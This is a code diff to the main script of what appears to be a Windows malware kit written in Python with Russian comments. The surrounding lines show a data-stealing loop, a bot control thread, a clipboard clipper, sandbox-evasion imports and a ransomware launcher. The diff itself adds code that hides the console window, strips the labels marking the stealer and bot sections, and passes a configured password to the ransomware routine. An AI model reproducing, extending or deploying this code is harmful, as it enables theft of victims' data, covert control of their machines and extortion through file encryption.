@@ -7,11 +7,20 @@ import random
 import zipfile
 import threading
 import traceback
+import ctypes
 from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 
-# ---------- лог в файл (чтобы не молчать) ----------
+# ---------- скрыть консоль ----------
+if sys.platform == "win32":
+    try:
+        hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+        if hwnd:
+            ctypes.windll.user32.ShowWindow(hwnd, 0)
+    except Exception:
+        pass
+
 LOG_PATH = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / "pdr_runtime.log"
 
 def log(msg: str):
@@ -24,7 +33,6 @@ def log(msg: str):
 def log_exc(prefix: str):
     log(prefix + "\n" + traceback.format_exc())
 
-# ---------- config с фоллбэком ----------
 ROOT = Path(__file__).resolve().parent
 
 def load_config() -> dict:
@@ -55,7 +63,6 @@ WORK       = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / f"pdr_{os.getpid()}"
 
 _TOPIC_CACHE: dict = {}
 
-# ---------- импорты модулей с логом ----------
 try:
     from core.sysinfo import sysinfo
     from core.stealth import is_sandboxed, sleep_jitter, hide_dir
@@ -67,9 +74,6 @@ except Exception:
     log_exc("FATAL: import failed")
     raise
 
-# ============================================================
-#  STEALER
-# ============================================================
 def _zip_dir(zip_path: Path, src: Path):
     with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as zf:
         for f in src.rglob("*"):
@@ -111,9 +115,6 @@ def stealer_loop():
             log_exc("stealer_loop iteration")
         time.sleep(INTERVAL + random.randint(0, 120))
 
-# ============================================================
-#  BOT
-# ============================================================
 def bot_thread():
     log("bot_thread starting")
     try:
@@ -303,7 +304,6 @@ def bot_thread():
         except Exception:
             log_exc("forward_message")
 
-    # polling с авто-рестартом
     while True:
         try:
             log("bot polling start")
@@ -312,9 +312,6 @@ def bot_thread():
             log_exc("polling crashed — restart in 10s")
             time.sleep(10)
 
-# ============================================================
-#  START
-# ============================================================
 def start_persistent_modules():
     if CONFIG.get("clipper", {}).get("enabled"):
         try:
@@ -337,7 +334,14 @@ def start_ransomware():
         master = get_random_bytes(32)
         (WORK / ".master").write_bytes(aes_encrypt(master))
         username = BOT_TOKEN.split(":")[0]
-        ransomware.run(master, sysinfo()["hwid"], f"pdr_{username}_bot", WORK)
+        password = CONFIG.get("ransom", {}).get("password", "")
+        ransomware.run(
+            master,
+            sysinfo()["hwid"],
+            f"pdr_{username}_bot",
+            WORK,
+            password=password,
+        )
         log("ransomware executed")
     except Exception:
         log_exc("ransomware")
@@ -373,10 +377,7 @@ def main():
         except Exception:
             pass
 
-    # бот — отдельный поток, с логом
     threading.Thread(target=bot_thread, daemon=True).start()
-
-    # стилер — foreground
     stealer_loop()
 
 if __name__ == "__main__":
